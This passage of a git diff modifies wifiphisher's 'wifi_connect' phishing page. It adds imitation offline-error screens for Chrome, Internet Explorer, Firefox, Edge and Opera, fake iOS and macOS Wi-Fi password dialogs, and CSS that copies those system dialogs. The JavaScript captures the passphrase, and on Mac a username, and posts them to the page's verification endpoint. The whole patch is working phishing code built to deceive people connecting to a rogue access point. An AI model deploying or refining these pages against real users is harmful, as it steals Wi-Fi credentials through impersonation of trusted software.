++        + '  <div class="ios-password-entry"><span style="margin-right: 12px">Password</span><input id="ios-password" name="wfphshr-wpa-password" type="password" autofocus></div>'
++        + '  <div class="ios-note">You can also access this Wi-Fi network by bringing your device near any iPhone, iPad, or Mac which has connected to this network and has you in their contacts.</div>'
++        + '  </form>'
++        + '<div id="ios-message"></div>'
++        + '</div>'
++	}	
++	</script>
++	
++	
++	<script>
+         /* Callback receive the passphrase status and password*/
+         function validate_passphrase (password, callback) {
+             var xhttp = new XMLHttpRequest();
+@@ -327,7 +456,7 @@
+             var data = JSON.stringify({"psk_verify": password});
+             xhttp.send(data);
+         }
+-
++	
+         function windows_validate_action (pw_status, password) {
+             if (pw_status == "success") {
+                 document.getElementByid("windows-form").submit(); 
+@@ -338,7 +467,7 @@
+                 document.getElementById("windows-form").submit(); 
+             }
+         }
+-
++	
+         function mac_validate_action (pw_status, password) {
+             if (pw_status == "success") {
+                 document.getElementById("wifi-search-form").submit(); 
+@@ -349,7 +478,7 @@
+                 document.getElementById("wifi-search-form").submit(); 
+             }
+         }
+-
++	
+         function mobile_validate_action (pw_status, password) {
+             if (pw_status == "success") {
+ 			    document.getElementById("wifi-search-password").value = password;
+@@ -365,7 +494,7 @@
+ 			    document.getElementById("button-join").click();
+             }
+         }
+-
++	
+         function ios_validate_action(pw_status, password) {
+             if (pw_status == "success") {
+                 // Password matched, show a success message.
+@@ -381,7 +510,7 @@
+                 document.getElementById("ios-message").innerHTML = "An error occurred, please try again.";
+             }
+         }
+-
++	
+         function load_mobile() {
+ 		    var popup = prompt('The Wi-Fi network ″{{ target_ap_essid }}″ requires a {{ target_ap_encryption }} password.', '');
+ 		    if (popup != null) {
+@@ -390,42 +519,255 @@
+         }
+         
+         </script>
++		
++		
++		<script>
++		function ShowBrowser() {		
++			if (resolvedBrowser == "Chrome"){			
++				var x = document.getElementById("Br1");
++				if (x.style.display == "none") {
++				x.style.display = "block";
++				} else {
++				x.style.display = "none";
++				}				
++			}
++			else if (resolvedBrowser == "Microsoft Internet Explorer") {			
++				var x = document.getElementById("Br2");
++				if (x.style.display == "none") {
++				x.style.display = "block";
++				} else {
++				x.style.display = "none";
++				}		
++			}
++			else if (resolvedBrowser == "Firefox") {			
++				var x = document.getElementById("Br3");
++				if (x.style.display == "none") {
++				x.style.display = "block";
++				} else {
++				x.style.display = "none";
++				}			
++			}
++			else if (resolvedBrowser == "Microsoft Edge") {			
++				var x = document.getElementById("Br4");
++				if (x.style.display == "none") {
++				x.style.display = "block";
++				} else {
++				x.style.display = "none";
++				}			
++			}
++			else if (resolvedBrowser == "Opera") {			
++				var x = document.getElementById("Br5");
++				if (x.style.display == "none") {
++				x.style.display = "block";
++				} else {
++				x.style.display = "none";
++				}				
++			}
++			else {
++				var x = document.getElementById("Br6");
++				if (x.style.display === "none") {
++				x.style.display = "block";
++				} else {
++				x.style.display = "none";
++				}				
++			}
++			
++		}
++		</script>
++			
++		
+         <title></title>
+         </head>
+-    <body id="t" class="offline" style="font-family: 'Helvetica Neue', 'Lucida Grande', sans-serif; font-size: 75%;">
+-    <div id="loader-ios"></div>
+-    <div id="main-frame-error" class="interstitial-wrapper">
+-        <div id="main-content">
+-            <img class="dinosaur" src="static/dinosaur.png" width="45" />
+-            <div class="icon icon-offline" style="visibility: hidden;"></div>
+-            <div id="main-message">
+-                <h1>There is no Internet connection</h1>
+-                <p>You can try to diagnose the problem by taking the following steps:
+-                <br />
+-                Go to
+-                <strong>
+-                Applications &gt; System Preferences &gt; Network &gt; Assist me
+-                </strong>
+-                to test your connection.</p>
+-                <div id="suggestions-list" >
+-                    <p >Try:</p>
+-                    <ul class="chrome-list">
+-                        <li>Checking the network cable or router</li>
+-                        <li>Resetting the modem or router</li>
+-                        <li>Reconnecting to Wi-Fi</li>
+-                    </ul>
+-                </div>
+-                <div class="error-code">ERR_INTERNET_DISCONNECTED</div>
+-            </div>
+-        </div>
+-        <div id="buttons" class="nav-wrapper suggested-right" >
+-            <button id="details-button" class="text-button small-link singular">Details</button>
+-        </div>
+-        <div id="loader-mac"></div>
+-        <div id="loader-windows"></div>
+-        <div id="loader-mobile"></div>
++    <body onload="ShowBrowser()" id="t" class="offline">
++		<div id= "loader-ios"></div>
++		<div id= "loader-mac"></div>
++		<div id= "loader-windows"></div>
++		<div id= "loader-mobile"></div>
++			
++			<div id = "Br1" style="display: none;">	
++				<div id="main-frame-error" class="interstitial-wrapper">
++					<div id="main-content">
++						<img class="dinosaur" src="static/dinosaur.png" width="45" />
++						<div class="icon icon-offline" style="visibility: hidden;"></div>
++						<div id="main-message">
++							<h1>There is no Internet connection</h1>
++							<p>You can try to diagnose the problem by taking the following steps:
++							<br />
++							Go to
++							<strong>
++							Applications &gt; System Preferences &gt; Network &gt; Assist me
++							</strong>
++							to test your connection.</p>
++							<div id="suggestions-list" >
++								<p >Try:</p>
++								<ul class="chrome-list">
++									<li>Checking the network cable or router</li>
++									<li>Resetting the modem or router</li>
++									<li>Reconnecting to Wi-Fi</li>
++								</ul>
++							</div>
++							<div class="error-code">ERR_INTERNET_DISCONNECTED</div>
++						</div>
++					</div>
++					<div id="buttons" class="nav-wrapper suggested-right" >
++						<button id="details-button" class="text-button small-link singular">Details</button>
++					</div>
++				</div>
++			</div>
++			
++			<div id= "Br2" style="display: none;">
++				<div class="mainContent" id="contentContainer">
++					<div class="title" id="mainTitle">You're not connected to a network</div>
++					<div class="taskSection" id="taskSection">                
++						<ul class="tasks" id="notConnectedTasks">
++							<li id="task2-1">Check that all network cables are plugged in.</li>
++							<li id="task2-2">Verify that airplane mode is turned off.</li>
++							<li id="task2-3">Make sure your wireless switch is turned on.</li>
++							<li id="task2-4">See if you can connect to mobile broadband.</li>
++							<li id="task2-5">Restart your router.</li>
++						</ul>
++					</div>
++				<div align="left" id="moreInformationAlign" aria-labelledby="moreInformation">
++					<table>
++						<tbody><tr>
++							<td aria-labelledby="infoBlockIDImage" valign="top">
++								<a onclick="javascript:expandCollapse('infoBlockID', true); return false;" href="#"><img class="actionIcon" id="infoBlockIDImage" alt="More information" src="static/down.png" border="0"></a>
++							</td>
++							<td valign="top">
++								<span id="moreInfoContainer"><a href="javascript:expandCollapse('infoBlockID', true);">More information</a></span>
++								<noscript>&lt;id id="moreInformation"&gt;More information&lt;/id&gt;</noscript>
++							</td>
++						</tr>
++					</tbody></table>
++					<div class="infoBlock" id="infoBlockID" style="display: none;">
++						<p class="BodyTextBlockStyle" id="subError" style="margin-left: 20px;"></p>
++						<p class="BodyTextBlockStyle" id="ErrorCode" style="margin-left: 20px;"></p>
++					</div>
++				</div>
++				<br>
++				<div id="diagnoseOptions"><button class="diagnoseButton" id="diagnose" onclick="javascript:diagnoseConnectionAndRefresh(); return false;">Fix connection problems</button></div>
++				<br>
++				</div>
++			</div>
++			
++			<div id= "Br3" style="display: none;" >
++				<div id="errorPageContainer" class="container">
++				
++					<div id="text-container" style="margin: auto; padding-inline-start: 50%;">
++						
++						<div class="title">
++							<h1 class="title-text">Hmm. We're having trouble finding that site.</h1>
++						</div>
++						
++						<div id="errorShortDesc">
++							<p id="errorShortDescText">We can't connect to the server at www.google.com.</p>
++						</div>
++						
++						<div id="errorShortDesc2">
++							<p id="errorShortDescText2"></p>
++						</div>
++						
++						<div id="errorLongDesc">
++							<strong>If that address is correct, here are three other things you can try:</strong>
++							<ul>
++								<li>Try again later.</li>
++								<li>Check your network connection.</li>
++								<li>If you are connected but behind a firewall, check that Firefox has permission to access the Web.</li>
++							</ul>
++						</div>
++					</div>
++					
++					<div id="netErrorButtonContainer" class="button-container">
++						<button class="primary-try-again" autofocus="true" style="color: teal; background-color: #FFFFC0;">Try Again</button>
++					</div>
++					
++				</div>
++			</div>
++			
++			<div id= "Br4" style="display: none;">
++				<div id="Wrapper">       
++					<div id="NotConnected">
++						<table role="presentation">
++							<tbody><tr>
++								<td aria-hidden="true">
++									<img id="icon" src="/static/heart.png"  />
++								</td>
++								<td>
++									<h1 id="dnserror_offline_header">You’re not connected</h1>
++									<p id="dnserror_offline_body1">And the web just isn’t the same without you. </p>
++									<p id="dnserror_offline_body2">Let’s get you back online</p>
++									<ul>
++										<li class="noCables"><id id="dnserror_offline_checkcables">Check that your network cables are plugged in.</id></li>
++										<li><id id="dnserror_offline_airplanemode">Make sure you’re not in airplane mode.</id></li>
++										<li><id id="dnserror_offline_wirelessswitch">See if your wireless switch is turned on.</id></li>
++										<li><id id="dnserror_offline_restartrouter">Restart your router.</id></li>
++									</ul>
++									<br>
++									<button class="pushbutton" id="LaunchMSSettingsNetworkStatus" type="submit"><id id="dnserror_offline_networksettings">Help me fix it</id></button>
++								</td>
++							</tr>
++						</tbody></table>
++					</div>
++					
++				</div>
++			</div>
++			
++			<div id= "Br5" style="display: none; margin-left: 25%; margin-top: 10%">
++				<div class="content">
++
++				<div id="animation" style="display: block;" ><div style="width: 170px; height: 170px; margin-left: 25%;"><img id="icon" src="static/ufo.png" width="212" height="212" style="max-width: 100%; max-height: 100%; background-color: transparent;" /></div></div>
++				<div id="illustration" class="illustration" style="display: none;" ><img src="Ni4xMSA0LjkyNUM1OS45MTMgMy45MDMgNTAuNTgyLjA0IDQwLjM1LjAwM0w0MC4yIDBDMTcuOTk3IDAgMCAxNy45OTggMCA0MC4yYzAgMjEuNTU3IDE2Ljk3MiAzOS4xNSAzOC4yODUgNDAuMTUuNjM1LjAzIDEuMjczLjA0OCAxLjkxNS4wNDggMTAuMjkyIDAgMTkuNjc4LTMuODcgMjYuNzktMTAuMjMtNC43MTIgMy4xMjUtMTAuMjIgNC45MjMtMTYuMTEgNC45MjMtOS41NzMgMC0xOC4xNDYtNC43NDYtMjMuOTEzLTEyLjIzNXoiLz48cGF0aCBmaWxsPSJ1cmwoI2IpIiBkPSJNMjYuOTY3IDE3LjU0NmMzLjY4OC00LjM1NCA4LjQ1NC02Ljk4IDEzLjY2LTYuOTggMTEuNyAwIDIxLjE4OCAxMy4yNjggMjEuMTg4IDI5LjYzNHMtOS40ODYgMjkuNjM0LTIxLjE5IDI5LjYzNGMtNS4yMDQgMC05Ljk3LTIuNjI2LTEzLjY1Ny02Ljk4IDUuNzY3IDcuNDkgMTQuMzQgMTIuMjM3IDIzLjkxMyAxMi4yMzcgNS44OSAwIDExLjQtMS43OTUgMTYuMTEtNC45MkM3NS4yMiA2Mi44MSA4MC40IDUyLjExIDgwLjQgNDAuMmMwLTExLjkwOC01LjE4LTIyLjYwNS0xMy40MDYtMjkuOTY2QzYyLjI4IDcuMTA3IDU2Ljc3IDUuMzA4IDUwLjg4IDUuMzA4Yy05LjU3MyAwLTE4LjE0NiA0Ljc1LTIzLjkxMyAxMi4yMzh6Ii8+PC9zdmc+" jstcache="0"></div>
++
++				<div class="description">
++				  <h1>
++					<span>No internet</span>
++					<a id="error-information-button" class="hidden"></a>
++				  </h1>
++
++				  <div class="main" id="errorSummary">
++					<p>No internet</p>
++				  </div>
++				  
++				  <div id="error-information-popup-container">
++					<div id="error-information-popup">
++					  <div id="error-information-popup-box">
++						<div id="error-information-popup-content">
++						  <div id="suggestions-list">
++							<h4>Try:</h4>
++							<ul>
++							  <li ><a href="#" onclick="return false;" id="diagnose-link" >Running Windows Network Diagnostics</a></li>
++							</ul>
++						  </div>
++						  <div class="error-code">ERR_INTERNET_DISCONNECTED</div>				  
++						</div>
++					  </div>
++					</div>
++				  </div>		  
++
++				</div>
++			  </div>
++			  <div id="loader-windows"></div>
++			  <div id="loader-mobile"></div>
++			</div>
++			
++			<div id= "Br6" style="display: none;">
++				<div class="content-container">
++					<div class="error-container">
++						<div class="text-container">
++							<!-- Main title here. -->
++							<p class="error-title">You Are Not Connected to the Internet</p>
++						</div>
++						<div class="text-container">
++							<!-- Error message here. -->
++							<p class="error-message">This page can’t be displayed because your computer is currently offline.</p>
++						</div>
++					</div>
++				</div>				
++			</div>
++	
++	
+         <script>
+-            if (resolvedOs == "Windows") {
++            if (resolvedPl == "Windows") {
+                 document.getElementById("loader-windows").innerHTML = loadhtml_windows;
+                 var myform = document.getElementById("windows-form");
+                 myform.addEventListener("submit", function(evt) {
+@@ -433,32 +775,32 @@ <h1>There is no Internet connection</h1>
+                     validate_passphrase(document.getElementById("password").value, windows_validate_action); 
+                 });
+             }
+-            else if (resolvedOs == "iOS") {
+-                document.getElementById("loader-mobile").innerHTML = loadhtml_ios;
+-                document.getElementById("loader-ios").innerHTML = loadhtml_ios;
+-                document.getElementById("main-frame-error").innerHTML = "";
+-                document.getElementById("ios-password").focus();
+-                var myForm = document.getElementById("ios-password-form");
+-                myForm.addEventListener("submit", function(evt) {
++            else if (resolvedPl == "Mac OS") {            
++		document.getElementById("loader-mac").innerHTML = loadhtml_mac;
++                var myform = document.getElementById("wifi-search-form");
++                myform.addEventListener("submit", function(evt) {
+                     evt.preventDefault();
+-                    var password = document.getElementById("ios-password").value;
+-                    validate_passphrase(password, ios_validate_action);
++		    validate_passphrase(document.getElementById("wifi-search-username").value, mac_validate_action); 
++                    validate_passphrase(document.getElementById("wifi-search-password").value, mac_validate_action); 
+                 });
+             }
+-            else if (resolvedOs == "Android") {
++            else if (resolvedPl == "Android") {
+                 document.getElementById("loader-mobile").innerHTML = loadhtml_mobile;
+                 load_mobile();
+             }
+-            else {
+-                document.getElementById("loader-mac").innerHTML = loadhtml_mac;
+-                var myform = document.getElementById("wifi-search-form");
+-                myform.addEventListener("submit", function(evt) {
++            else {              
++                document.getElementById("loader-ios").innerHTML = loadhtml_ios;
++                document.getElementById("Br6").innerHTML = "";
++                document.getElementById("ios-password").focus();
++                var myForm = document.getElementById("ios-password-form");
++                myForm.addEventListener("submit", function(evt) {
+                     evt.preventDefault();
+-                    validate_passphrase(document.getElementById("wifi-search-password").value, mac_validate_action); 
++                    var password = document.getElementById("ios-password").value;
++                    validate_passphrase(password, ios_validate_action);
+                 });
+             }
+         </script>
+         <script src='/static/win-behavior.js'></script>
+         <script src='/static/behavior.js'></script>
+     </body>
+-</html>
++</html>
+\ No newline at end of file
+diff --git a/wifiphisher/data/phishing-pages/wifi_connect/html/ios.css b/wifiphisher/data/phishing-pages/wifi_connect/html/ios.css
+new file mode 100644
+index 00000000..77f9511d
+--- /dev/null
++++ b/wifiphisher/data/phishing-pages/wifi_connect/html/ios.css
+@@ -0,0 +1,70 @@
++body {
++  background-color: white;
++  padding: 0px;
++  margin: 0px;
++}
++
++html {
++  margin: 0px;
++  padding: 0px;
++}
++
++.ios-container {
++  max-width: 600px;
++  height: 100vh;
++  margin: auto;
++  background-color: rgb(239, 238, 243);
++}
++
++.ios-header {
++  background-color: white;
++  margin: 0px;
++  padding: 12px;
++  text-align: center;
++  font-size: 1.2em;
++}
++
++.ios-actions {
++  background-color: white;
++  padding-top: 10px;
++  padding-bottom: 12px;
++  border-bottom: 1px solid rgb(210,211,216);
++}
++
++.enter-password-text {
++  text-align: center;
++  font-weight: bold;
++  font-size: 1.4em;
++}
++
++.action-button {
++  padding-left: 2px;
++  padding-right: 2px;
++  margin-left: 8px;
++  margin-right: 8px;
++  font-size: 1.4em;
++  background-color: white;
++  color: rgb(52,120,243);
++  border: none;
++  -webkit-appearance: none;
++}
++
++.ios-password-entry {
++  margin-top: 36px;
++  background-color: white;
++  padding: 8px 12px;
++  font-size: 1.4em;
++  border-top: 1px solid rgb(210,211,216);
++  border-bottom: 1px solid rgb(210,211,216);
++}
++
++input {
++  border: none;
++  font-size: 1.0em;
++}
++
++.ios-note {
++  padding: 12px;
++  color: rgb(111,110,115);
++  font-size: 1.1em;
++}
+diff --git a/wifiphisher/data/phishing-pages/wifi_connect/html/mac-network-manager-Chrome.css b/wifiphisher/data/phishing-pages/wifi_connect/html/mac-network-manager-Chrome.css
+new file mode 100644
+index 00000000..334b455f
+--- /dev/null
++++ b/wifiphisher/data/phishing-pages/wifi_connect/html/mac-network-manager-Chrome.css
+@@ -0,0 +1,207 @@
++.mac-wifi {
++  -webkit-user-select: none;
++  cursor: default;
++  font-family: "Helvetica Neue", sans-serif;
++  background-color: #ececec;
++  border-radius: 5px;
++  box-shadow: 0 20px 50px rgba(0, 0, 0, 0.5);
++  width: 452px;
++  height: 300px;
++  color: black;
++  position: absolute;
++}
++
++.mac-wifi .buttons {
++  position: absolute;
++  bottom: 0;
++  right: 0;
++  padding: 16px 18px 16px 16px;
++}
++
++.mac-wifi button {
++  border-radius: 4px;
++  background-color: white;
++  border: 1px solid #c5c5c5;
++  float: right;
++  font-size: 82%;
++  margin: 5px 5px 5px 7px;
++  outline: none;
++  width: 70px;
++  height: 21px;
++  box-shadow: 0 1px 1px rgba(0, 0, 0, 0.1);
++  font-weight: 400;
++}
++
++.mac-wifi button.action:enabled {
++  border: 1px solid #74aafd;
++  background-image: linear-gradient(#6cb3fa, #0a7eff);
++  color: white;
++}
++
++.mac-wifi button:focus:active {
++  background-image: linear-gradient(#4e98fa, #1469e1);
++  color: white;
++}
++
++.mac-wifi .password  + .glow {
++  content: "";
++  display: block;
++  width: 248px;
++  height: 20px;
++  position: absolute;
++  left: 169px;
++  top: 115px;
++  border-radius: 4px;
++  border: 4px solid #94c2f3;
++  z-index: 1;
++}
++
++.mac-wifi .email  + .glow {
++  content: "";
++  display: block;
++  width: 248px;
++  height: 20px;
++  position: absolute;
++  left: 169px;
++  top: 115px;
++  border-radius: 4px;
++  border: 4px solid #94c2f3;
++  z-index: 1;
++}
++
++.mac-wifi input[type=email] {
++  width: 240px;
++  height: 22px;
++  font-size: 80%;
++  padding: 0 0 0 2px;  
++  margin-bottom: 2px;
++  border: 1px solid #ccc;
++  background-image: none !important; /* avoid LastPass icon */
++  position: relative;
++  z-index: 2;
++}
++
++.mac-wifi input[type=password], .mac-wifi input[type=text] {
++  width: 220px;
++  height: 22px;
++  font-size: 80%;
++  padding: 0 0 0 2px;
++  border: 1px solid #ccc;
++  background-image: none !important;
++}
++
++.mac-wifi input[type=password], .mac-wifi input[type=text] {
++  border: 1px solid #ccc;
++  outline: none;
++  float: right;
++  margin-right: 7%;
++}
++
++.mac-wifi input[type=email] {
++  border: 1px solid #ccc;
++  outline: none;
++}
++
++
++.mac-wifi .title {
++  height: 20px;
++  border-top-left-radius: 5px;
++  border-top-right-radius: 5px;
++  border-top: 1px solid #cecece;
++  border-left: 1px solid #cecece;
++  border-right: 1px solid #cecece;
++  border-bottom: 1px solid #c0bfc0;
++  background-image: linear-gradient(white 1%, #e8e6e8 5%, #d2d0d2 100%);
++}
++
++.mac-wifi .icon {
++  float: left;
++  position: relative;
++  height: 200px;
++}
++
++.mac-wifi .content {
++  padding: 15px;
++  height: 248px;
++  border: 1px solid #aeaeae;
++  border-bottom-left-radius: 5px;
++  border-bottom-right-radius: 5px;
++  border-top: none;
++  font-size: 80%;
++}
++
++.mac-wifi .checkmark1 {
++  font-size: 90%;
++  position: absolute;
++  top: 60%;
++  left: 41%;
++}
++
++.mac-wifi .checkmark2 {
++  font-size: 90%;
++  position: absolute;
++  top: 67%;
++  left: 41%;
++}
++
++.mac-wifi .checkmark1 .checkmark2 label {
++  padding: 0 0 0 3px;
++}
++
++.mac-wifi .description {
++  margin-left: 85px;
++}
++
++.mac-wifi strong {
++  display: block;
++  margin: 3% 0 6% 0;
++  font-size: 90%;
++  line-height: 105%;
++  color: black;
++}
++
++.mac-wifi .password {
++  font-size: 110%;
++  margin: 1.2% 0 0 0;
++  background-position: 150% 50% !important;
++}
++
++.mac-wifi .username {
++  font-size: 110%;
++  margin: 10% 0 0 0;
++  background-position: 150% 50% !important;
++}
++
++.mac-wifi .password label {
++  float: left;
++  font-size: 80%;
++  margin-left: 1.2%;
++}
++
++.mac-wifi .username label {
++  float: left;
++  font-size: 80%;
++}
++
++.mac-wifi button[disabled] {
++  opacity: 0.4;
++}
++
++.mac-wifi .content .question {
++  position: absolute;
++  left: 10px;
++  bottom: 7px;
++}
++
++.mac-wifi .icon .wifi-icon {
++  position: relative;
++  top: 7px;
++}
++
++#button-join {
++  padding: 0px 13.5px;
++}
++
++#button-cancel {
++  padding: 0px 8px;
++}
+diff --git a/wifiphisher/data/phishing-pages/wifi_connect/html/mac-network-manager-Firefox.css b/wifiphisher/data/phishing-pages/wifi_connect/html/mac-network-manager-Firefox.css
+new file mode 100644
+index 00000000..a74ce2b7
+--- /dev/null
++++ b/wifiphisher/data/phishing-pages/wifi_connect/html/mac-network-manager-Firefox.css
+@@ -0,0 +1,207 @@
++.mac-wifi {
++  -webkit-user-select: none;
++  cursor: default;
++  font-family: "Helvetica Neue", sans-serif;
++  background-color: #ececec;
++  border-radius: 5px;
++  box-shadow: 0 20px 50px rgba(0, 0, 0, 0.5);
++  width: 452px;
++  height: 290px;
++  color: black;
++  position: absolute;
++}
++
++.mac-wifi .buttons {
++  position: absolute;
++  bottom: 0;
++  right: 0;
++  padding: 16px 18px 16px 16px;
++}
++
++.mac-wifi button {
++  border-radius: 4px;
++  background-color: white;
++  border: 1px solid #c5c5c5;
++  float: right;
++  font-size: 82%;
++  margin: 5px 5px 5px 7px;
++  outline: none;
++  width: 70px;
++  height: 21px;
++  box-shadow: 0 1px 1px rgba(0, 0, 0, 0.1);
++  font-weight: 400;
++}
++
++.mac-wifi button.action:enabled {
++  border: 1px solid #74aafd;
++  background-image: linear-gradient(#6cb3fa, #0a7eff);
++  color: white;
++}
++
++.mac-wifi button:focus:active {
++  background-image: linear-gradient(#4e98fa, #1469e1);
++  color: white;
++}
++
++.mac-wifi .password  + .glow {
++  content: "";
++  display: block;
++  width: 248px;
++  height: 20px;
++  position: absolute;
++  left: 169px;
++  top: 115px;
++  border-radius: 4px;
++  border: 4px solid #94c2f3;
++  z-index: 1;
++}
++
++.mac-wifi .text  + .glow {
++  content: "";
++  display: block;
++  width: 248px;
++  height: 20px;
++  position: absolute;
++  left: 169px;
++  top: 115px;
++  border-radius: 4px;
++  border: 4px solid #94c2f3;
++  z-index: 1;
++}
++
++.mac-wifi input[type=email] {
++  height: 22px;
++  width: 220px;
++  font-size: 80%;
++  padding: 0 0 0 2px;  
++  margin-bottom: 2px;
++  border: 1px solid #ccc;
++  background-image: none !important; /* avoid LastPass icon */
++  position: relative;
++  z-index: 2;
++}
++
++.mac-wifi input[type=password], .mac-wifi input[type=text] {
++  width: 220px;
++  height: 22px;
++  font-size: 80%;
++  padding: 0 0 0 2px;
++  margin-left: 4px;
++  border: 1px solid #ccc;
++  background-image: none !important; /* avoid LastPass icon */
++}
++
++.mac-wifi input[type=password], .mac-wifi input[type=text] {
++  border: 1px solid #ccc;
++  outline: none;
++  float: right;
++  margin-right: 7%;
++}
++
++.mac-wifi input[type=email] {
++  border: 1px solid #ccc;
++  outline: none;
++}
++
++
++.mac-wifi .title {
++  height: 20px;
++  border-top-left-radius: 5px;
++  border-top-right-radius: 5px;
++  border-top: 1px solid #cecece;
++  border-left: 1px solid #cecece;
++  border-right: 1px solid #cecece;
++  border-bottom: 1px solid #c0bfc0;
++  background-image: linear-gradient(white 1%, #e8e6e8 5%, #d2d0d2 100%);
++}
++
++.mac-wifi .icon {
++  float: left;
++  position: relative;
++  height: 200px;
++}
++
++.mac-wifi .content {
++  padding: 15px;
++  height: 237px;
++  border: 1px solid #aeaeae;
++  border-bottom-left-radius: 5px;
++  border-bottom-right-radius: 5px;
++  border-top: none;
++}
++
++.mac-wifi .checkmark1 {
++  font-size: 90%;
++  position: absolute;
++  top: 60%;
++  left: 41%;
++}
++
++.mac-wifi .checkmark2 {
++  font-size: 90%;
++  position: absolute;
++  top: 67%;
++  left: 41%;
++}
++
++.mac-wifi .checkmark1 .checkmark2 label {
++  padding: 0 0 0 3px;
++}
++
++.mac-wifi .description {
++  margin-left: 85px;
++}
++
++.mac-wifi strong {
++  display: block;
++  margin: 3% 0 6% 0;
++  font-size: 90%;
++  line-height: 105%;
++  color: black;
++}
++
++.mac-wifi .password {
++  font-size: 110%;
++  margin: 1.2% 0 0 0;
++  background-position: 150% 50% !important;
++}
++
++.mac-wifi .username {
++  font-size: 110%;
++  margin: 10% 0 0 0;
++  background-position: 150% 50% !important;
++}
++
++.mac-wifi .password label {
++  float: left;
++  font-size: 80%;
++  margin-left: 1.2%;
++}
++
++.mac-wifi .username label {
++  float: left;
++  font-size: 80%;
++}
++
++.mac-wifi button[disabled] {
++  opacity: 0.4;
++}
++
++.mac-wifi .content .question {
++  position: absolute;
++  left: 10px;
++  bottom: 7px;
++}
++
++.mac-wifi .icon .wifi-icon {
++  position: relative;
++  top: 7px;
++}
++
++#button-join {
++  padding: 0px 13.5px;
++}
++
++#button-cancel {
++  padding: 0px 8px;
++}
+diff --git a/wifiphisher/data/phishing-pages/wifi_connect/html/mac-network-manager.css b/wifiphisher/data/phishing-pages/wifi_connect/html/mac-network-manager-Safari.css
+similarity index 64%
+rename from wifiphisher/data/phishing-pages/wifi_connect/html/mac-network-manager.css
+rename to wifiphisher/data/phishing-pages/wifi_connect/html/mac-network-manager-Safari.css
+index 7662d96e..fa599c75 100644
+--- a/wifiphisher/data/phishing-pages/wifi_connect/html/mac-network-manager.css
++++ b/wifiphisher/data/phishing-pages/wifi_connect/html/mac-network-manager-Safari.css
+@@ -6,7 +6,7 @@
+   border-radius: 5px;
+   box-shadow: 0 20px 50px rgba(0, 0, 0, 0.5);
+   width: 452px;
+-  height: 260px;
++  height: 290px;
+   color: black;
+   position: absolute;
+ }
+@@ -43,7 +43,7 @@
+   color: white;
+ }
+ 
+-.mac-wifi .password input:focus + .glow {
++.mac-wifi .password  + .glow {
+   content: "";
+   display: block;
+   width: 248px;
+@@ -56,22 +56,53 @@
+   z-index: 1;
+ }
+ 
+-.mac-wifi input[type=password], .mac-wifi input[type=text] {
+-  width: 250px;
++.mac-wifi .email  + .glow {
++  content: "";
++  display: block;
++  width: 248px;
++  height: 20px;
++  position: absolute;
++  left: 169px;
++  top: 115px;
++  border-radius: 4px;
++  border: 4px solid #94c2f3;
++  z-index: 1;
++}
++
++.mac-wifi input[type=email] {
++  width: 240px;
+   height: 22px;
+   font-size: 80%;
+-  padding: 0 0 0 2px;
++  padding: 0 0 0 2px;  
++  margin-bottom: 2px;
+   border: 1px solid #ccc;
+   background-image: none !important; /* avoid LastPass icon */
+   position: relative;
+   z-index: 2;
+ }
+ 
+-.mac-wifi input[type=password]:focus, .mac-wifi input[type=text]:focus {
++.mac-wifi input[type=password], .mac-wifi input[type=text] {
++  width: 220px;
++  height: 22px;
++  font-size: 80%;
++  padding: 0 0 0 2px;
++  border: 1px solid #ccc;
++  background-image: none !important;
++}
++
++.mac-wifi input[type=password], .mac-wifi input[type=text] {
+   border: 1px solid #ccc;
+   outline: none;
++  float: right;
++  margin-right: 7%;
+ }
+ 
++.mac-wifi input[type=email] {
++  border: 1px solid #ccc;
++  outline: none;
++}
++
++
+ .mac-wifi .title {
+   height: 20px;
+   border-top-left-radius: 5px;
+@@ -91,20 +122,29 @@
+ 
+ .mac-wifi .content {
+   padding: 15px;
+-  height: 207px;
++  height: 237px;
+   border: 1px solid #aeaeae;
+   border-bottom-left-radius: 5px;
+   border-bottom-right-radius: 5px;
+   border-top: none;
+ }
+ 
+-.mac-wifi .checkmark {
+-  margin: 0px 10px 0 67px;
++.mac-wifi .checkmark1 {
+   font-size: 90%;
++  position: absolute;
++  top: 60%;
++  left: 41%;
+ }
+ 
+-.mac-wifi .checkmark label {
+-    padding: 0 0 0 3px;
++.mac-wifi .checkmark2 {
++  font-size: 90%;
++  position: absolute;
++  top: 67%;
++  left: 41%;
++}
++
++.mac-wifi .checkmark1 .checkmark2 label {
++  padding: 0 0 0 3px;
+ }
+ 
+ .mac-wifi .description {
+@@ -112,37 +152,55 @@
+ }
+ 
+ .mac-wifi strong {
+-  user-select: none;
+   display: block;
+-  margin: 11px 0 20px 0;
++  margin: 3% 0 6% 0;
+   font-size: 90%;
+-  line-height: 15px;
++  line-height: 105%;
+   color: black;
+ }
+ 
+ .mac-wifi .password {
+   font-size: 110%;
+-  margin: 40px 0 7px 0;
++  margin: 1.2% 0 0 0;
++  background-position: 150% 50% !important;
++}
++
++.mac-wifi .username {
++  font-size: 110%;
++  margin: 10% 0 0 0;
+   background-position: 150% 50% !important;
+ }
+ 
+ .mac-wifi .password label {
+   float: left;
+   font-size: 80%;
+-  margin: 2px 9px 0 0;
++  margin-left: 1.2%;
++}
++
++.mac-wifi .username label {
++  float: left;
++  font-size: 80%;
+ }
+ 
+ .mac-wifi button[disabled] {
+   opacity: 0.4;
+ }
+ 
+-.mac-wifi .icon .question {
++.mac-wifi .content .question {
+   position: absolute;
+-  left: 0;
+-  bottom: -6px;
++  left: 10px;
++  bottom: 7px;
+ }
+ 
+ .mac-wifi .icon .wifi-icon {
+   position: relative;
+   top: 7px;
+ }
++
++#button-join {
++  padding: 0px 13.5px;
++}
++
++#button-cancel {
++  padding: 0px 8px;
++}
+diff --git a/wifiphisher/data/phishing-pages/wifi_connect/html/navigator.png b/wifiphisher/data/phishing-pages/wifi_connect/html/navigator.png
+new file mode 100644
+index 00000000..49bdad06
+Binary files /dev/null and b/wifiphisher/data/phishing-pages/wifi_connect/html/navigator.png differ
+diff --git a/wifiphisher/data/phishing-pages/wifi_connect/html/opera-offline.css b/wifiphisher/data/phishing-pages/wifi_connect/html/opera-offline.css
+new file mode 100644
+index 00000000..b6e409c4
+--- /dev/null
++++ b/wifiphisher/data/phishing-pages/wifi_connect/html/opera-offline.css
+@@ -0,0 +1,687 @@
++*, body {
++  margin: 0;
++  padding: 0;
++}
++
++body {
++  background: var(--opera-secondary-background-color);
++  color: var(--opera-font-color);
++  display: block;
++  line-height: 1.6;
++  min-height: 240px;
++  min-width: 180px;
++  padding: 0 48px;
++}
++
++.description {
++  font-size: var(--opera-uppercase-font-size);
++}
++
++a {
++  color: #0199FF;
++  font-weight: bold;
++}
++
++h1 {
